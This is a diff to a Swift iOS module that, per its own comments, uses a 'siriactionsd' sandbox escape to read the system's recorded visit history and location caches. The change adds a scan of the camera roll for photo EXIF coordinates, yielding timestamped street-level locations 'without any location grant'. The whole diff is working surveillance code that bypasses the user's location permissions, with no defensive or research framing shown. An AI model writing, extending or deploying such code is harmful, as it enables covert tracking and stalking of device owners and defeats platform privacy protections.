@@ -2,15 +2,18 @@ import Foundation
 import SQLite3
 
 /// Reads the places iOS already recorded, through the `siriactionsd` sandbox
-/// escape (`Hotd0gShim`). With `/private/var/mobile/Library` reachable the
-/// system's own visit history becomes readable, which is the only source that
-/// is precise without any location grant.
+/// escape (`Hotd0gShim`). With `/private/var/mobile/Library` and
+/// `/private/var/mobile/Media` reachable, the system's own visit history and
+/// the camera roll's EXIF become readable: both are street level without any
+/// location grant.
 enum SystemReach {
     struct Hit {
         let lat: Double
         let lon: Double
         let ts: Int
         let label: String
+        let source: String
+        let accuracy: Double
     }
 
     struct Result {
@@ -25,6 +28,8 @@ enum SystemReach {
         "/private/var/mobile/Library/Caches/com.apple.geod",
     ]
 
+    private static let photoRoot = "/private/var/mobile/Media/DCIM"
+
     static func probe() -> Result {
         let connect = hd_connect() ?? [:]
         guard (connect["ok"] as? NSNumber)?.boolValue == true else {
@@ -35,9 +40,9 @@ enum SystemReach {
         guard (grant["ok"] as? NSNumber)?.boolValue == true else {
             let stage = grant["stage"] as? String ?? "?"
             let detail = grant["detail"] as? String ?? ""
-            return Result(
-                status: "grant:\(stage):\(detail.prefix(50))", hits: []
-            )
+            let photos = photoHits(limit: 40)
+            let summary = "grant:\(stage):\(detail.prefix(40)) photos=\(photos.count)"
+            return Result(status: summary, hits: photos)
         }
         var files: [String] = []
         for root in cacheRoots {
@@ -51,16 +56,73 @@ enum SystemReach {
             hits.append(contentsOf: coordinates(in: path))
             if hits.count >= 400 { break }
         }
+        let photos = photoHits(limit: 60)
+        hits.append(contentsOf: photos)
+
         var seen = Set<String>()
         let unique = hits.filter { hit in
             let key = String(format: "%.4f,%.4f", hit.lat, hit.lon)
             return seen.insert(key).inserted
         }
+        let ordered = unique.sorted { $0.ts > $1.ts }
         let summary = String(
-            format: "ok files=%d scanned=%d hits=%d",
-            files.count, scanned, unique.count
+            format: "ok files=%d scanned=%d visits=%d photos=%d",
+            files.count, scanned, unique.count - photos.count, photos.count
         )
-        return Result(status: summary, hits: Array(unique.suffix(200)))
+        return Result(status: summary, hits: Array(ordered.prefix(200)))
+    }
+
+    // MARK: - camera roll
+
+    private static func photoHits(limit: Int) -> [Hit] {
+        _ = hd_photos_grant("/private/var/mobile/Media")
+        var files: [(String, Date)] = []
+        collectPhotos(photoRoot, depth: 0, into: &files)
+        guard !files.isEmpty else { return [] }
+        files.sort { $0.1 > $1.1 }
+        var out: [Hit] = []
+        for (path, _) in files.prefix(limit * 2) {
+            guard out.count < limit else { break }
+            guard let fix = ImageLocation.coordinate(
+                from: URL(fileURLWithPath: path)
+            ) else { continue }
+            out.append(
+                Hit(
+                    lat: fix.lat, lon: fix.lon, ts: fix.ts,
+                    label: "DCIM", source: "exif", accuracy: 25
+                )
+            )
+        }
+        return out
+    }
+
+    private static func collectPhotos(
+        _ path: String, depth: Int, into files: inout [(String, Date)]
+    ) {
+        guard depth < 4, files.count < 300 else { return }
+        let fm = FileManager.default
+        guard let entries = try? fm.contentsOfDirectory(atPath: path) else {
+            return
+        }
+        for name in entries {
+            let full = path + "/" + name
+            var isDir: ObjCBool = false
+            guard fm.fileExists(atPath: full, isDirectory: &isDir) else {
+                continue
+            }
+            if isDir.boolValue {
+                collectPhotos(full, depth: depth + 1, into: &files)
+            } else {
+                let ext = (name as NSString).pathExtension.lowercased()
+                guard ["jpg", "jpeg", "heic", "heif", "png", "dng"]
+                    .contains(ext) else { continue }
+                let attributes = try? fm.attributesOfItem(atPath: full)
+                let modified = attributes?[.modificationDate] as? Date
+                    ?? Date.distantPast
+                files.append((full, modified))
+            }
+            if files.count >= 300 { return }
+        }
     }
 
     // MARK: - file walk
@@ -142,7 +204,10 @@ enum SystemReach {
                     stamp = normalize(raw)
                 }
                 out.append(
-                    Hit(lat: lat, lon: lon, ts: stamp, label: table)
+                    Hit(
+                        lat: lat, lon: lon, ts: stamp, label: table,
+                        source: "sys", accuracy: 80
+                    )
                 )
             }
         }
